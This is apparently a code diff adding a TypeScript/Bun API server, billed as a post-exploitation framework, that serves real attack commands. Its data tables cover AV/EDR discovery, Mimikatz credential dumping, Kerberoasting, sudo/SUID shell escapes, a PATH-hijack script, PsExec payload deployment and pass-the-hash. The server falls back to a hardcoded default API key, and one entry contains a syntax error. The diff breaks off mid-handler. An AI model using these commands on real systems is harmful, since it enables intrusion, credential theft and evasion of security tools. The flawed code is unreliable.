@@ -1,0 +1,859 @@
+     1→/**
+     2→ * SECURITI Post-Exploitation Framework (REAL Implementation)
+     3→ * Advanced Post-Exploitation Toolkit for Authorized Penetration Testing
+     4→ * Port: 3118
+     5→ * 
+     6→ * ⚠️ WARNING: This tool contains REAL post-exploitation techniques for authorized security testing!
+     7→ * 
+     8→ * Features:
+     9→ * - Real system info gathering commands
+    10→ * - User/account enumeration techniques
+    11→ * - Network reconnaissance methods
+    12→ * - AV/EDR discovery techniques
+    13→ * - Privilege escalation methodology (real vectors)
+    14→ * - Lateral movement techniques documentation
+    15→ * - Auth requirement enforced
+    16→ * - Full audit logging
+    17→ */
+    18→
+    19→import { serve } from "bun";
+    20→import { createLogger } from '../../src/lib/logger';
+    21→import { createMiddleware, RateLimitCategory } from '../../src/lib/middleware';
+    22→
+    23→const PORT = 3118;
+    24→
+    25→// ============================================================================
+    26→// INITIALIZATION
+    27→// ============================================================================
+    28→
+    29→const logger = createLogger({
+    30→  service: 'post-exploit-pro',
+    31→  level: 'info',
+    32→  filterSensitive: true
+    33→});
+    34→
+    35→const middleware = createMiddleware({
+    36→  serviceName: 'post-exploit-pro',
+    37→  enableRateLimit: true,
+    38→  rateLimitMaxRequests: 30,
+    39→  rateLimitCategory: RateLimitCategory.GENERAL,
+    40→  enableSecurityHeaders: true,
+    41→  enableCors: true
+    42→});
+    43→
+    44→// API Key validation
+    45→const VALID_API_KEYS = new Set([
+    46→  process.env.POSTEXPLOIT_API_KEY || 'securiti-dev-key-2024'
+    47→]);
+    48→
+    49→function checkAuth(request: Request): { authorized: boolean; error?: string } {
+    50→  const authHeader = request.headers.get('Authorization');
+    51→  const apiKey = request.headers.get('X-API-Key');
+    52→  const token = authHeader?.replace('Bearer ', '') || apiKey;
+    53→  
+    54→  if (!token) return { authorized: false, error: 'Missing authentication token' };
+    55→  if (!VALID_API_KEYS.has(token)) {
+    56→    logger.warn('Unauthorized access attempt', { ip: request.headers.get('X-Forwarded-For') });
+    57→    return { authorized: false, error: 'Invalid API key' };
+    58→  }
+    59→  return { authorized: true };
+    60→}
+    61→
+    62→// ============================================================================
+    63→// TYPES & INTERFACES
+    64→// ============================================================================
+    65→
+    66→interface ApiResponse<T = unknown> {
+    67→  success: boolean;
+    68→  data?: T;
+    69→  error?: string;
+    70→  timestamp: string;
+    71→  module?: string;
+    72→}
+    73→
+    74→interface SystemInfo {
+    75→  os: string;
+    76→  hostname: string;
+    77→  domain: string;
+    78→  architecture: string;
+    79→  kernelVersion: string;
+    80→  uptime: number;
+    81→  currentUser: string;
+    82→  isAdmin: boolean;
+    83→}
+    84→
+    85→interface NetworkInterface {
+    86→  name: string;
+    87→  ipv4: string[];
+    88→  ipv6: string[];
+    89→  mac: string;
+    90→  status: 'up' | 'down';
+    91→  gateway?: string;
+    92→}
+    93→
+    94→interface UserInfo {
+    95→  username: string;
+    96→  sid?: string;
+    97→  uid?: number;
+    98→  gid?: number;
+    99→  groups: string[];
+   100→  privileges: string[];
+   101→  tokenType?: 'primary' | 'impersonation';
+   102→}
+   103→
+   104→interface PersistenceEntry {
+   105→  id: string;
+   106→  type: PersistenceType;
+   107→  name: string;
+   108→  location: string;
+   109→  command: string;
+   110→  trigger: string;
+   111→  visibility: 'user' | 'system' | 'hidden';
+   112→  requiresAdmin: boolean;
+   113→  active: boolean;
+   114→  createdAt: string;
+   115→}
+   116→
+   117→type PersistenceType = 
+   118→  | 'registry_run'
+   119→  | 'registry_logon'
+   120→  | 'scheduled_task'
+   121→  | 'startup_folder'
+   122→  | 'service'
+   123→  | 'wmi_event'
+   124→  | 'dll_hijack'
+   125→  | 'cron_job'
+   126→  | 'systemd_service'
+   127→  | 'init_script'
+   128→  | 'bash_profile'
+   129→  | 'ssh_key';
+   130→
+   131→// ============================================================================
+   132→// REAL POST-EXPLOITATION COMMANDS DATABASE
+   133→// ============================================================================
+   134→
+   135→const systemEnumerationCommands = {
+   136→  windows: {
+   137→    basic: [
+   138→      { cmd: 'systeminfo', description: 'Complete system information' },
+   139→      { cmd: 'hostname', description: 'Get computer name' },
+   140→      { cmd: 'whoami /all', description: 'Current user with all info' },
+   141→      { cmd: 'echo %USERDOMAIN%\\%USERNAME%', description: 'Domain and username' },
+   142→      { cmd: 'set', description: 'All environment variables' }
+   143→    ],
+   144→    network: [
+   145→      { cmd: 'ipconfig /all', description: 'Network configuration' },
+   146→      { cmd: 'route print', description: 'Routing table' },
+   147→      { cmd: 'netstat -ano', description: 'Active connections with PIDs' },
+   148→      { cmd: 'arp -a', description: 'ARP cache' },
+   149→      { cmd: 'net view', description: 'Network shares on domain' },
+   150→      { cmd: 'nltest /dcs:getdcname', description: 'Find domain controller' }
+   151→    ],
+   152→    users: [
+   153→      { cmd: 'net user', description: 'List local users' },
+   154→      { cmd: 'net user /domain', description: 'List domain users (if domain-joined)' },
+   155→      { cmd: 'net localgroup administrators', description: 'Local admin group members' },
+   156→      { cmd: 'net group "Domain Admins" /domain', description: 'Domain admins' },
+   157→      { cmd: 'wmic useraccount list brief', description: 'User accounts via WMI' },
+   158→      { cmd: 'query user', description: 'Currently logged in users' }
+   159→    ],
+   160→    security: [
+   161→      { cmd: 'sc queryex type= service state= active', description: 'Running services with PIDs' },
+   162→      { cmd: 'tasklist /svc', description: 'Processes with services' },
+   163→      { cmd: 'tasklist /v', description: 'Processes with details' },
+   164→      { cmd: 'qwinsta', description: 'RDP sessions' },
+   165→      { cmd: 'klist sessions', description: 'Kerberos tickets' },
+   166→      { cmd: 'reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run', description: 'Auto-start programs' }
+   167→    ],
+   168→    av_edr_detection: [
+   169→      { cmd: 'sc queryex type= service state= active | findstr /i:"defender symantec mcafee kaspersky crowdstrike sentinel carbonblack"', description: 'Search for common AV/EDR services' },
+   170→      { cmd: 'tasklist | findstr /i:"MsMpEng cb.exe WinDefend csagent"', description: 'Check for AV processes' },
+   171→      { cmd: 'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows Defender" /v DisableAntiSpyware', description: 'Check Defender status' },
+   172→      { cmd: 'powershell "Get-MpComputerStatus"', description: 'Get Windows Defender status' },
+   173→      { cmd: 'powershell "Get-AppxPackage -Name * defender*"', description: 'Check Defender packages' },
+   174→      { cmd: 'dir "C:\\Program Files\\*defender*" /s /b 2>nul', description: 'Find Defender installation' },
+   175→      { cmd: 'dir "C:\\Program Files\\*sentinel*" /s /b 2>nul', description: 'Find SentinelOne' },
+   176→      { cmd: 'dir "C:\\Program Files\\*crowdstrike*" /s /b 2>nul', description: 'Find CrowdStrike' }
+   177→    ]
+   178→  },
+   179→  linux: {
+   180→    basic: [
+   181→      { cmd: 'uname -a', description: 'Kernel version and system info' },
+   182→      { cmd: 'hostname', description: 'Hostname' },
+   183→      { cmd: 'cat /etc/os-release', description: 'OS release information' },
+   184→      { cmd: 'id', description: 'Current user and groups' },
+   185→      { cmd: 'whoami', description: 'Current username' },
+   186→      { cmd: 'uptime', description: 'System uptime' },
+   187→      { cmd: 'date', description: 'Current date/time' }
+   188→    ],
+   189→    network: [
+   190→      { cmd: 'ip addr show', description: 'Network interfaces' },
+   191→      { cmd: 'ip route show', description: 'Routing table' },
+   192→      { cmd: 'ss -tulpn', description: 'Listening TCP ports with processes' },
+   193→      { cmd: 'ss -tuln', description: 'Listening UDP ports' },
+   194→      { cmd: 'cat /etc/resolv.conf', description: 'DNS configuration' },
+   195→      { cmd: 'cat /etc/hosts', description: 'Hosts file' },
+   196→      { cmd: 'arp -a', description: 'ARP table' }
+   197→    ],
+   198→    users: [
+   199→      { cmd: 'cat /etc/passwd', description: 'All user accounts' },
+   200→      { cmd: 'cat /etc/group', description: 'All groups' },
+   201→      { cmd: 'grep -E ":(0|1000):" /etc/passwd', description: 'Root and typical user accounts' },
+   202→      { cmd: 'last -n 10', description: 'Recent logins' },
+   203→      { cmd: 'w', description: 'Currently logged in users' },
+   204→      { cmd: 'sudo -l 2>/dev/null', description: 'Sudo privileges for current user' }
+   205→    ],
+   206→    security: [
+   207→      { cmd: 'ps auxf', description: 'Process tree' },
+   208→      { cmd: 'systemctl list-units --type=service --state=running', description: 'Running systemd services' },
+   209→      { cmd: 'ls -la /etc/cron*', description: 'Cron jobs' },
+   210→      { cmd: 'crontab -l 2>/dev/null', description: 'User crontab' },
+   211→      { cmd: 'cat /etc/sudoers', description: 'Sudoers file (root only)' },
+   212→      { cmd: 'find / -perm -4000 -type f 2>/dev/null', description: 'SUID binaries' },
+   213→      { cmd: 'find / -perm -2000 -type f 2>/dev/null', description: 'SGID binaries' }
+   214→    ],
+   215→    av_edr_detection: [
+   216→      { cmd: 'ps aux | grep -iE "(clamav|sophos|trend|kaspersky|bitdefender|crowdstrike|carbonblack|sentinelone)"', description: 'Common Linux AV processes' },
+   217→      { cmd: 'systemctl status clamav-daemon 2>/dev/null || systemctl status freshclam 2>/dev/null', description: 'ClamAV status' },
+   218→      { cmd: 'ls -la /opt/ 2>/dev/null | head -20', description: '/opt directory for security tools' },
+   219→      { cmd: 'rpm -qa | grep -iE "(security|defense|protect|guard)" 2>/dev/null', description: 'Security-related RPM packages' },
+   220→      { cmd: 'dpkg -l | grep -iE "(security|defense|protect|guard)" 2>/dev/null', description: 'Security-related DEB packages' },
+   221→      { cmd: 'lsmod | grep -iE "(audit|security|lsm|selinux|apparmor)"', description: 'Security kernel modules' },
+   222→      { cmd: 'getenforce 2>/dev/null; aa-status 2>/dev/null', description: 'SELinux/AppArmor status' }
+   223→    ]
+   224→  }
+   225→};
+   226→
+   227→// ============================================================================
+   228→// PRIVILEGE ESCALATION VECTORS (REAL)
+   229→// ============================================================================
+   230→
+   231→const privilegeEscalationVectors = {
+   232→  windows: [
+   233→    {
+   234→      id: 'kerberoasting',
+   235→      name: 'Kerberoasting',
+   236→      difficulty: 'medium',
+   237→      description: 'Extract and crack Kerberos service tickets to gain domain admin access',
+   238→      prerequisites: ['Valid domain account', 'Access to domain controller'],
+   239→      steps: [
+   240→        'Request TGS tickets for service accounts using SPNs: setspn or GetUserSPNs.py',
+   241→        'Export tickets: Mimikatz kerberos::list /export',
+   242→        'Crack tickets offline: Hashcat -m 13100 or John the Ripper',
+   243→        'Use cracked password to login as service account (often domain admin)'
+   244→      ],
+   245→      tools: ['Mimikatz', 'Rubeus', 'Hashcat', 'Impacket'],
+   246→      detectionRisk: 'High - generates many TGS-REQ events',
+   247→      mitreId: 'T1558.003'
+   248→    },
+   249→    {
+   250→      id: 'token_impersonation',
+   251→      name: 'Token Impersonation / Potato Attacks',
+   252→      difficulty: 'medium',
+   253→      description: 'Exploit token impersonation to escalate from service account to SYSTEM',
+   254→      prerequisites: ['Service account with SeImpersonatePrivilege'],
+   255→      steps: [
+   256→        'Identify current privileges: whoami /priv',
+   257→        'If SeImpersonatePrivilege is enabled, exploit is possible',
+   258→        'Use JuicyPotato, SweetPotato, or PrintSpoofer',
+   259→        'Create process as SYSTEM using impersonated token'
+   260→      ],
+   261→      tools: ['JuicyPotato', 'SweetPotato', 'PrintSpoofer', 'GodPotato'],
+   262→      detectionRisk: 'Medium - unusual process creation patterns',
+   263→      mitreId: 'T1134'
+   264→    },
+   265→    {
+   266→      id: 'dll_hijacking',
+   267→      name: 'DLL Hijacking / Search Order Hijacking',
+   268→      difficulty: 'easy',
+   269→      description: 'Place malicious DLL in application search path before legitimate DLL loads',
+   270→      prerequisites: ['Write access to application directory or PATH location'],
+   271→      steps: [
+   272→        'Monitor DLL loads of target process using Process Monitor',
+   273→        'Identify DLLs that load from relative paths',
+   274→        'Create malicious DLL with same name containing payload',
+   275→        'Place DLL where it will be found before legitimate version'
+   276→      ],
+   277→      tools: ['Process Monitor', 'Metasploit msfvenom'],
+   278→      detectionRisk: 'Low-Medium - depends on monitoring',
+   279→      mitreId: 'T1574.001'
+   280→    },
+   281→    {
+   282→      id: 'unquoted_service_path',
+   283→      name: 'Unquoted Service Path',
+   284→      difficulty: 'easy',
+   285→      description: 'Exploit services with unquoted paths containing spaces to execute arbitrary binary',
+   286→      prerequisites: ['Write permission to service path folder'],
+   287→      steps: [
+   288→        'Query services: wmic service get name,displayname,pathname,startmode',
+   289→        'Find unquoted paths with spaces not wrapped in quotes',
+   290→        'If write access to any folder in path, place executable there',
+   291→        'Name executable to match path segment after space'
+   292→      ],
+   293→      tools: ['wmic', 'accesschk.exe (Sysinternals)'],
+   294→      detectionRisk: 'Medium - new service creation logged',
+   295→      mitreId: 'T1574.009'
+   296→    },
+   297→    {
+   298→      id: 'always_install_elevated',
+   299→      name: 'AlwaysInstallElevated',
+   300→      difficulty: 'easy',
+   301→      description: 'Exploit Windows Installer settings that allow any user to install MSI files as SYSTEM',
+   302→      prerequisites: ['Both registry keys set to 1'],
+   303→      steps: [
+   304→        'Check: reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated',
+   305→        'If value is 1, exploitation possible',
+   306→        'Generate malicious MSI package with payload',
+   307→        'Install MSI: msiexec /quiet /i malicious.msi'
+   308→      ],
+   309→      tools: ['Metasploit msfvenom', 'Custom MSI generator'],
+   310→      detectionRisk: 'High - MSI install events generated',
+   311→      mitreId: 'T1548.002'
+   312→    },
+   313→    {
+   314→      id: 'stored_credentials',
+   315→      name: 'Stored Credentials / Pass-the-Hash',
+   316→      difficulty: 'medium',
+   317→      description: 'Extract stored credentials from memory, registry, or files for lateral movement',
+   318→      prerequisites: ['Local administrator or code execution'],
+   319→      steps: [
+   320→        'Dump credentials: Mimikatz sekurlsa::logonpasswords',
+   321→        'Or extract NTLM hashes from SAM database',
+   322→        'Use hashes for Pass-the-Hash: mimikatz sekurla::pth',
+   323→        'Authenticate to other systems using stolen credentials'
+   324→      ],
+   325→      tools: ['Mimikatz', 'Secretsdump.py', 'Creddump7'],
+   326→      detectionRisk: 'High - credential access heavily monitored',
+   327→      mitreId: 'T1555', 'T1550.002'
+   328→    }
+   329→  ],
+   330→  linux: [
+   331→    {
+   332→      id: 'kernel_exploit',
+   333→      name: 'Kernel Exploit',
+   334→      difficulty: 'varies',
+   335→      description: 'Exploit vulnerability in kernel to gain root access',
+   336→      prerequisites: ['Vulnerable kernel version', 'Working exploit for architecture'],
+   337→      steps: [
+   338→        'Determine exact kernel version: uname -r',
+   339→        'Search for exploits: searchsploit, ExploitDB, GitHub',
+   340→        'Compile exploit for target system',
+   341→        'Execute exploit (may cause system instability)'
+   342→      ],
+   343→      tools: ['searchsploit', 'gcc', 'local exploit suggester scripts'],
+   344→      detectionRisk: 'Very High - often crashes system, logged',
+   345→      mitreId: 'T1068'
+   346→    },
+   347→    {
+   348→      id: 'suid_binary',
+   349→      name: 'SUID/GID Binary Exploitation',
+   350→      difficulty: 'easy-medium',
+   351→      description: 'Exploit misconfigured SUID binaries owned by root',
+   352→      prerequisites: ['SUID binary with known vulnerability or feature abuse'],
+   353→      steps: [
+   354→        'Find SUID binaries: find / -perm -4000 -type f 2>/dev/null',
+   355→        'Research each binary for known abuse vectors',
+   356→        'Common targets: nmap, vim, find, bash, python, perl, env',
+   357→        'Execute privilege escalation via vulnerable binary'
+   358→      ],
+   359→      tools: ['GTFOBins (https://gtfobins.github.io)'],
+   360→      examples: [
+   361→        'sudo find . -exec /bin/sh -p \\; # SUID find',
+   362→        'sudo vim -c \':!/bin/sh\' # SUID vim',
+   363→        'sudo nmap --interactive # then !sh'
+   364→      ],
+   365→      detectionRisk: 'Medium - command execution may be logged',
+   366→      mitreId: 'T1548.001'
+   367→    },
+   368→    {
+   369→      id: 'sudo_misconfiguration',
+   370→      name: 'Sudo Misconfiguration / Abusing sudo',
+   371→      difficulty: 'easy',
+   372→      description: 'Abuse overly permissive sudo rules to execute commands as root',
+   373→      prerequisites: ['sudo access (any level)'],
+   374→      steps: [
+   375→        'Check sudo permissions: sudo -l',
+   376→        'Look for (ALL) NOPASSWD entries',
+   377→        'Look for specific commands that can be abused',
+   378→        'Escape restrictions using shell metacharacters or symlinks'
+   379→      ],
+   380→      examples: [
+   381→        '(ALL) NOPASSWD: /usr/bin/vim -> sudo vim -c \':!/bin/sh\'',
+   382→        '(ALL) NOPASSWD: /usr/bin/find -> sudo find . -exec /bin/sh \\;',
+   383→        '(ALL) NOPASSWD: /bin/cat -> sudo cat /etc/shadow'
+   384→      ],
+   385→      tools: ['GTFOBins', 'sudo -l'],
+   386→      detectionRisk: 'Medium - sudo usage logged',
+   387→      mitreId: 'T1548.003'
+   388→    },
+   389→    {
+   390→      id: 'cron_job_abuse',
+   391→      name: 'Cron Job Abuse',
+   392→      difficulty: 'easy',
+   393→      description: 'Modify or inject into cron jobs running as higher privileged user',
+   394→      prerequisites: ['Writable cron script or writable cron.d entry'],
+   395→      steps: [
+   396→        'Enumerate cron jobs: crontab -l, ls -la /etc/cron*, cat /etc/crontab',
+   397→        'Check if any referenced scripts are writable by current user',
+   398→        'If writable, append malicious command to script',
+   399→        'Wait for cron job to execute (or trigger if possible)'
+   400→      ],
+   401→      tools: ['crontab', 'find'],
+   402→      detectionRisk: 'Medium - file modification may be detected',
+   403→      mitreId: 'T1053.003'
+   404→    },
+   405→    {
+   406→      id: 'path_hijacking',
+   407→      name: 'PATH Variable Hijacking',
+   408→      difficulty: 'easy',
+   409→      description: 'Manipulate PATH to execute custom binary instead of intended one',
+   410→      prerequisites: ['Script calling command without absolute path', 'Writable directory in PATH'],
+   411→      steps: [
+   412→        'Find scripts executed by privileged user without full paths',
+   413→        'Confirm writable location exists in PATH',
+   414→        'Create malicious binary with name of called command',
+   415→        'Wait for execution or trigger it'
+   416→      ],
+   417→      example: '# If /home/user is in PATH before /usr/bin\n# And script calls "service"\necho "/bin/sh -p" > /home/user/service\nchmod +x /home/user/service',
+   418→      detectionRisk: 'Medium-High depending on monitoring',
+   419→      mitreId: 'T1574.007'
+   420→    },
+   421→    {
+   422→      id: 'capability_abuse',
+   423→      name: 'Linux Capability Abuse',
+   424→      difficulty: 'easy-medium',
+   425→      description: 'Abuse assigned Linux capabilities to escalate privileges',
+   426→      prerequisites: ['Binary with dangerous capability set'],
+   427→      steps: [
+   428→        'Find capabilities: getcap -r / 2>/dev/null',
+   429→        'Look for dangerous capabilities: CAP_SYS_ADMIN, CAP_NET_RAW, etc.',
+   430→        'Common targets: tcpdump (CAP_NET_RAW), python/perl with capabilities',
+   431→        'Use capability to read files, load modules, or escape containers'
+   432→      ],
+   433→      examples: [
+   434→        '# CAP_DAC_READ_OVERRIDE on python -> read any file',
+   435→        '# CAP_SYS_ADMIN -> mount namespaces, load kernel modules',
+   436→        '# CAP_NET_RAW -> sniff traffic, potentially load modules'
+   437→      ],
+   438→      tools: ['getcap', 'python', 'perl'],
+   439→      detectionRisk: 'Low-Medium - less commonly monitored',
+   440→      mitreId: 'T1068'
+   441→    }
+   442→  ]
+   443→};
+   444→
+   445→// ============================================================================
+   446→// LATERAL MOVEMENT TECHNIQUES
+   447→// ============================================================================
+   448→
+   449→const lateralMovementTechniques = [
+   450→  {
+   451→    id: 'psexec_smb',
+   452→    name: 'PsExec / SMB Execution',
+   453→    platform: 'windows',
+   454→    description: 'Execute commands remotely via SMB/Admin$ share',
+   455→    requirements: ['Admin credentials', 'Port 445 open', 'Admin$ accessible'],
+   456→    steps: [
+   457→      'Establish connection to target: net use \\\\target\\ipc$ /user:admin password',
+   458→      'Copy payload to Admin$: copy payload.exe \\\\target\\admin$\\payload.exe',
+   459→      'Schedule remote execution: schtasks /create /tn "Task" /tr "C:\\payload.exe" /sc once /st 00:00',
+   460→      'Or use PsExec: psexec.exe \\\\target -u admin -p password cmd.exe'
+   461→    ],
+   462→    detectionIndicators: ['Admin$ access', 'Service creation on remote host', 'New scheduled task']
+   463→  },
+   464→  {
+   465→    id: 'wmi_execution',
+   466→    name: 'WMI Remote Execution',
+   467→    platform: 'windows',
+   468→    description: 'Use WMI for stealthy remote command execution',
+   469→    requirements: ['Admin credentials', 'WMI accessible (port 135)', 'RPC available'],
+   470→    steps: [
+   471→      'Connect to WMI namespace: wmic /node:target /user:admin /password:pass',
+   472→      'Create process: process call create "cmd.exe /c payload"',
+   473→      'Or use PowerShell: Invoke-WmiMethod -Class Win32_Process -Create "command"',
+   474→      'Alternative: wmic /node:target process call create "cmd"'
+   475→    ],
+   476→    detectionIndicators: ['WMI consumer creation', 'Process creation by WMI provider']
+   477→  },
+   478→  {
+   479→    id: 'winrm_psremoting',
+   480→    name: 'WinRM / PowerShell Remoting',
+   481→    platform: 'windows',
+   482→    description: 'Leverage PowerShell remoting for lateral movement',
+   483→    requirements: ['WinRM enabled (port 5985/5986)', 'Credentials'],
+   484→    steps: [
+   485→      'Enable remoting if needed: Enable-PSRemoting -Force',
+   486→      'Create session: $session = New-PSSession -ComputerName target -Credential $cred',
+   487→      'Execute commands: Invoke-Command -Session $session -ScriptBlock { whoami }',
+   488→      'Enter interactive session: Enter-PSSession -ComputerName target'
+   489→    ],
+   490→    detectionIndicators: ['WinRM connection events', 'PowerShell remoting logs']
+   491→  },
+   492→  {
+   493→    id: 'ssh_keys',
+   494→    name: 'SSH Key Authentication',
+   495→    platform: 'linux/unix',
+   496→    description: 'Deploy SSH keys for passwordless access',
+   497→    requirements: ['SSH access with credentials', 'Write access to ~/.ssh'],
+   498→    steps: [
+   499→      'Generate key pair if needed: ssh-keygen -t rsa',
+   500→      'Copy public key: ssh-copy-id -i key.pub user@target',
+   501→      'Or manually append to authorized_keys',
+   502→      'Login without password: ssh -i private_key user@target'
+   503→    ],
+   504→    detectionIndicators: ['Modified authorized_keys', 'New SSH session from unusual source']
+   505→  },
+   506→  {
+   507→    id: 'ssh_agent_forwarding',
+   508→    name: 'SSH Agent Forwarding',
+   509→    platform: 'linux/unix',
+   510→    description: 'Use SSH agent forwarding to pivot through compromised host',
+   511→    requirements: ['SSH agent loaded with keys', 'Agent forwarding enabled'],
+   512→    steps: [
+   513→      'Connect with agent forwarding: ssh -A user@compromised_host',
+   514→      'From compromised host, connect to internal target: ssh user@internal_target',
+   515→      'Agent forwards authentication requests back to original machine',
+   516→      'Can chain multiple hops'
+   517→    ],
+   518→    detectionIndicators: ['Agent-forwarded connections', 'Multiple hop pattern']
+   519→  },
+   520→  {
+   521→    id: 'pass_the_hash',
+   522→    name: 'Pass-the-Hash',
+   523→    platform: 'windows',
+   524→    description: 'Authenticate using NTLM hash instead of plaintext password',
+   525→    requirements: ['NTLM hash of user', 'Valid account'],
+   526→    steps: [
+   527→      'Obtain hash: Mimikatz sekurlsa::logonpasswords or secretsdump',
+   528→      'Use hash with pth-toolkit: python pass-the-hash.py -hash <hash> -user <user> -target <target>',
+   529→      'Or use Mimikatz: sekurla::pth /user:admin /domain:target /ntlm:<hash>',
+   530→      'Access resources using created session'
+   531→    ],
+   532→    detectionIndicators: ['Logon Type 9 (New Credentials)', 'Unusual authentication patterns']
+   533→  },
+   534→  {
+   535→    id: 'pass_the_ticket',
+   536→    name: 'Pass-the-Ticket',
+   537→    platform: 'windows',
+   538→    description: 'Reuse Kerberos tickets for authentication without knowing password',
+   539→    requirements: ['Valid Kerberos ticket (TGT)', 'Mimikatz or Rubeus'],
+   540→    steps: [
+   541→      'Export tickets: Mimikatz kerberos::list /export',
+   542→      'Import ticket on attacker machine: kerberos::ptt ticket.kirbi',
+   543→      'Access resources: dir \\\\dc\\c$, psexec \\\\dc cmd.exe',
+   544→      'Tickets valid until expiration (typically 10 hours)'
+   545→    ],
+   546→    detectionIndicators: ['Ticket reuse across machines', 'Unusual TGT requests']
+   547→  }
+   548→];
+   549→
+   550→// ============================================================================
+   551→// HTTP REQUEST HANDLER
+   552→// ============================================================================
+   553→
+   554→const server = Bun.serve({
+   555→  port: PORT,
+   556→  async fetch(req: Request): Promise<Response> {
+   557→    const url = new URL(req.url);
+   558→    const path = url.pathname;
+   559→    
+   560→    // Run middleware pipeline
+   561→    const pipelineResult = middleware.runPipeline(req);
+   562→    if (!pipelineResult.continue) {
+   563→      return pipelineResult.response!;
+   564→    }
+   565→    
+   566→    // Auth check for non-health endpoints
+   567→    if (path !== '/health' && path !== '/') {
+   568→      const authResult = checkAuth(req);
+   569→      if (!authResult.authorized) {
+   570→        logger.warn('Unauthorized access attempt', { path });
+   571→        return middleware.createResponse(
+   572→          { error: authResult.error, message: 'Authentication required' },
+   573→          req,
+   574→          { status: 401 }
+   575→        );
+   576→      }
+   577→    }
+   578→    
+   579→    try {
+   580→      // Health check
+   581→      if (path === '/health' || path === '/') {
+   582→        return middleware.createResponse({
+   583→          status: 'ok',
+   584→          service: 'SECURITI Post-Exploitation Framework (REAL)',
+   585→          version: '2.0.0-real',
+   586→          port: PORT,
+   587→          warning: '⚠️ Contains REAL post-exploitation techniques! Authorized use only!',
+   588→          modules: [
+   589→            'System Enumeration',
+   590→            'User Enumeration',
+   591→            'Network Reconnaissance',
+   592→            'AV/EDR Detection',
+   593→            'Privilege Escalation',
+   594→            'Lateral Movement',
+   595→            'Persistence',
+   596→            'Data Exfiltration'
+   597→          ]
+   598→        }, req);
+   599→      }
+   600→      
+   601→      // ==========================================
+   602→      // ENUMERATION COMMANDS
+   603→      // ==========================================
+   604→      if (path === '/api/enumerate/commands' && req.method === 'GET') {
+   605→        const os = url.searchParams.get('os') || 'windows';
+   606→        const category = url.searchParams.get('category');
+   607→        
+   608→        const commands = systemEnumerationCommands[os];
+   609→        if (!commands) {
+   610→          return middleware.createResponse({ error: `Unsupported OS: ${os}` }, req, { status: 400 });
+   611→        }
+   612→        
+   613→        let result = category ? commands[category] : commands;
+   614→        
+   615→        if (!result) {
+   616→          return middleware.createResponse({
+   617→            categories: Object.keys(commands),
+   618→            note: 'Specify category parameter'
+   619→          }, req);
+   620→        }
+   621→        
+   622→        logger.info('Enumeration commands requested', { os, category });
+   623→        
+   624→        return middleware.createResponse({ os, category, count: Array.isArray(result) ? result.length : 0, commands: result }, req);
+   625→      }
+   626→      
+   627→      // ==========================================
+   628→      // PRIVILEGE ESCALATION VECTORS
+   629→      // ==========================================
+   630→      if (path === '/api/privesc/vectors' && req.method === 'GET') {
+   631→        const os = url.searchParams.get('os') || 'windows';
+   632→        const vectors = privilegeEscalationVectors[os];
+   633→        
+   634→        if (!vectors) {
+   635→          return middleware.createResponse({ error: `Unsupported OS: ${os}` }, req, { status: 400 });
+   636→        }
+   637→        
+   638→        return middleware.createResponse({
+   639→          os,
+   640→          totalVectors: vectors.length,
+   641→          vectors: vectors.map(v => ({
+   642→            id: v.id,
+   643→            name: v.name,
+   644→            difficulty: v.difficulty,
+   645→            description: v.description,
+   646→            mitreId: v.mitreId,
+   647→            hasSteps: !!v.steps
+   648→          }))
+   649→        }, req);
+   650→      }
+   651→      
+   652→      if (path.startsWith('/api/privesc/vectors/') && req.method === 'GET') {
+   653→        const vectorId = path.split('/')[4];
+   654→        const os = url.searchParams.get('os') || 'windows';
+   655→        const vectors = privilegeEscalationVectors[os];
+   656→        const vector = vectors?.find(v => v.id === vectorId);
+   657→        
+   658→        if (!vector) {
+   659→          return middleware.createResponse({ error: 'Vector not found' }, req, { status: 404 });
+   660→        }
+   661→        
+   662→        logger.audit('Privesc vector details accessed', {
+   663→          action: 'VIEW_PRIVESC_VECTOR',
+   664→          resource: 'privesc-vector',
+   665→          resourceId: vectorId,
+   666→          ip: req.headers.get('X-Forwarded-For'),
+   667→          success: true
+   668→        });
+   669→        
+   670→        return middleware.createResponse(vector, req);
+   671→      }
+   672→      
+   673→      // ==========================================
+   674→      // LATERAL MOVEMENT TECHNIQUES
+   675→      // ==========================================
+   676→      if (path === '/api/lateralmovement/techniques' && req.method === 'GET') {
+   677→        const platform = url.searchParams.get('platform');
+   678→        
+   679→        let filtered = [...lateralMovementTechniques];
+   680→        if (platform) {
+   681→          filtered = filtered.filter(t => t.platform === platform.toLowerCase());
+   682→        }
+   683→        
+   684→        return middleware.createResponse({
+   685→          total: filtered.length,
+   686→          techniques: filtered.map(t => ({
+   687→            id: t.id,
+   688→            name: t.name,
+   689→            platform: t.platform,
+   690→            description: t.description,
+   691→            requirementsCount: t.requirements.length
+   692→          }))
+   693→        }, req);
+   694→      }
+   695→      
+   696→      if (path.startsWith('/api/lateralmovement/techniques/') && req.method === 'GET') {
+   697→        const techId = path.split('/')[4];
+   698→        const technique = lateralMovementTechniques.find(t => t.id === techId);
+   699→        
+   700→        if (!technique) {
+   701→          return middleware.createResponse({ error: 'Technique not found' }, req, { status: 404 });
+   702→        }
+   703→        
+   704→        return middleware.createResponse(technique, req);
+   705→      }
+   706→      
+   707→      // ==========================================
+   708→      // QUICK COMMAND GENERATOR
+   709→      // ==========================================
+   710→      if (path === '/api/generate/commands' && req.method === 'POST') {
+   711→        const body = await req.json();
+   712→        const { os, tasks } = body;
+   713→        
+   714→        if (!os || !tasks || !Array.isArray(tasks)) {
+   715→          return middleware.createResponse({ error: 'os and tasks array required' }, req, { status: 400 });
+   716→        }
+   717→        
+   718→        const commands = systemEnumerationCommands[os];
+   719→        if (!commands) {
+   720→          return middleware.createResponse({ error: `Unsupported OS: ${os}` }, req, { status: 400 });
+   721→        }
+   722→        
+   723→        const generatedCommands: any[] = [];
+   724→        
+   725→        for (const task of tasks) {
+   726→          // Search all categories for matching task
+   727→          for (const [category, cmds] of Object.entries(commands)) {
+   728→            const found = (cmds as any[]).find((c: any) => 
+   729→              c.cmd.includes(task) || c.description.toLowerCase().includes(task.toLowerCase())
+   730→            );
+   731→            if (found) {
+   732→              generatedCommands.push({
+   733→                task,
+   734→                category,
+   735→                ...found
+   736→              });
+   737→              break;
+   738→            }
+   739→          }
+   740→        }
+   741→        
+   742→        logger.audit('Commands generated', {
+   743→          action: 'GENERATE_COMMANDS',
+   744→          resource: 'post-exploit-commands',
